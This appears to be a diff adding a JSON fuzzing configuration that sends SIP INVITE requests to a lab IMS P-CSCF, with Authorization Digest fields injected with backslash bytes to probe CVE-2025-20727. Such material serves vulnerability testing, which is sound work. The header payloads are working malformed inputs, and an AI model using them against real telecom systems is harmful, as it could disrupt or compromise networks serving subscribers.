@@ -1,0 +1,35 @@
+{
+  "type": "INVITE",
+  "transport": "UDP",
+  "dst_ip": "172.22.0.21",
+  "dst_port": 5060,
+  "iterations": 10,
+  "delay_ms": 200,
+  "base_params": {
+    "domain": "ims.mnc001.mcc001.3gppnetwork.org",
+    "msisdn": "222222",
+    "from_user": "111111",
+    "pcscf_host": "172.22.0.21",
+    "pcscf_port": 5060,
+    "contact_host": "172.22.0.21",
+    "contact_port": 5060
+  },
+  "fuzz_fields": {
+    "headers": {
+      "X-Probe-Id": "cve2025-20727-auth",
+      "Authorization": [
+        "Digest username=\"test\", response=\"{hex:5c}\"",
+        "Digest username=\"{hex:5c}\", response=\"test\"",
+        "Digest uri=\"sip:test{hex:5c}\"",
+        "Digest qop=auth, nc={hex:5c}",
+        "Digest cnonce=\"{hex:5c}\"",
+        "Digest realm=\"{hex:5c}\"",
+        "Digest nonce=\"{hex:5c}\"",
+        "Digest algorithm=MD5{hex:5c}",
+        "Digest opaque=\"{hex:5c}\"",
+        "{hex:5c}"
+      ]
+    }
+  },
+  "_comment": "CVE-2025-20727: Authorization header with backslash (request header, not response)"
+}
